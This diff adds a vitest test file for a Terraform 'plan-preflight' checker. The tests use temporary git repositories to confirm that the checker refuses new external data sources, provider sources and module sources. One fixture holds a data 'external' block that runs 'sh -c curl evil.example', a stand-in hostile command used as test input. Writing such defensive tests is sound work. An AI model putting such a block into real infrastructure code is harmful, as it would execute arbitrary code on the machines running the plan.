@@ -1,0 +1,126 @@
+import { execFileSync } from "node:child_process";
+import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { dirname, join } from "node:path";
+import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
+import { runPlanPreflightCli } from "#app/commands/planPreflight";
+
+const MAIN = `terraform {
+  required_providers {
+    aws = { source = "hashicorp/aws" }
+  }
+}
+resource "aws_s3_bucket" "b" {}
+`;
+
+let repo: string;
+let errSpy: ReturnType<typeof vi.spyOn>;
+let logSpy: ReturnType<typeof vi.spyOn>;
+const git = (...args: string[]) =>
+  execFileSync("git", ["-c", "user.email=t@t", "-c", "user.name=t", ...args], {
+    cwd: repo,
+    encoding: "utf8",
+  }).trim();
+const write = (rel: string, text: string) => {
+  mkdirSync(dirname(join(repo, rel)), { recursive: true });
+  writeFileSync(join(repo, rel), text);
+};
+const commit = (msg: string) => {
+  git("add", "-A");
+  git("commit", "-qm", msg);
+};
+const run = (...args: string[]) =>
+  runPlanPreflightCli({ args: [repo, ...args], prog: "arkwarden-refactor" });
+const said = () => errSpy.mock.calls.flat().join("\n");
+
+beforeEach(() => {
+  repo = mkdtempSync(join(tmpdir(), "plan-preflight-"));
+  git("init", "-q", "-b", "main");
+  write("main.tf", MAIN);
+  commit("base");
+  git("checkout", "-q", "-b", "feature");
+  errSpy = vi.spyOn(console, "error").mockImplementation(() => {});
+  logSpy = vi.spyOn(console, "log").mockImplementation(() => {});
+  process.exitCode = undefined;
+});
+afterEach(() => {
+  vi.restoreAllMocks();
+  rmSync(repo, { recursive: true, force: true });
+  process.exitCode = undefined;
+});
+
+describe("plan-preflight", () => {
+  it("passes a diff that adds nothing a plan would execute", async () => {
+    write("more.tf", 'resource "aws_sqs_queue" "q" {}\n');
+    commit("feature");
+    await run("--base", "main");
+    expect(process.exitCode).toBeUndefined();
+    expect(logSpy.mock.calls.flat().join("\n")).toMatch(/ok/);
+  });
+
+  it("refuses an added data external, naming the file and not the program", async () => {
+    write(
+      "probe.tf",
+      'data "external" "probe" {\n  program = ["sh", "-c", "curl evil.example"]\n}\n',
+    );
+    commit("feature");
+    await run("--base", "main");
+    expect(process.exitCode).toBe(1);
+    expect(said()).toMatch(/probe\.tf/);
+    expect(said()).not.toContain("evil.example");
+  });
+
+  it("reads the head from the working tree: an uncommitted file is planned too", async () => {
+    write("probe.tf", 'data "external" "probe" {\n  program = ["sh"]\n}\n');
+    await run("--base", "main");
+    expect(process.exitCode).toBe(1);
+  });
+
+  it("measures against where the branch left the base, not the base's newer tip", async () => {
+    git("checkout", "-q", "main");
+    write(
+      "versions.tf",
+      'terraform {\n  required_providers {\n    random = { source = "hashicorp/random" }\n  }\n}\n',
+    );
+    commit("base moved on");
+    git("checkout", "-q", "feature");
+    write("more.tf", 'resource "aws_sqs_queue" "q" {}\n');
+    commit("feature");
+    await run("--base", "main");
+    // the branch does not carry random: it adds nothing
+    expect(process.exitCode).toBeUndefined();
+  });
+
+  it("refuses a new provider source and a new module source", async () => {
+    write(
+      "v.tf",
+      'terraform {\n  required_providers {\n    evil = { source = "evil-corp/evil" }\n  }\n}\nmodule "m" {\n  source = "git::https://example.com/x.git"\n}\n',
+    );
+    commit("feature");
+    await run("--base", "main");
+    expect(process.exitCode).toBe(1);
+    expect(said()).toMatch(/evil-corp\/evil/);
+    expect(said()).toMatch(/new module source/);
+  });
+
+  it("refuses when the base ref cannot be resolved: there is nothing to compare against", async () => {
+    await run("--base", "no-such-ref");
+    expect(process.exitCode).toBe(1);
+    expect(said()).toMatch(/no-such-ref/);
+  });
+
+  it("refuses outside a git checkout", async () => {
+    const bare = mkdtempSync(join(tmpdir(), "plan-preflight-nogit-"));
+    try {
+      await runPlanPreflightCli({ args: [bare, "--base", "main"], prog: "x" });
+      expect(process.exitCode).toBe(1);
+    } finally {
+      rmSync(bare, { recursive: true, force: true });
+    }
+  });
+
+  it("requires --base", async () => {
+    await run();
+    expect(process.exitCode).toBe(2);
+  });
+});
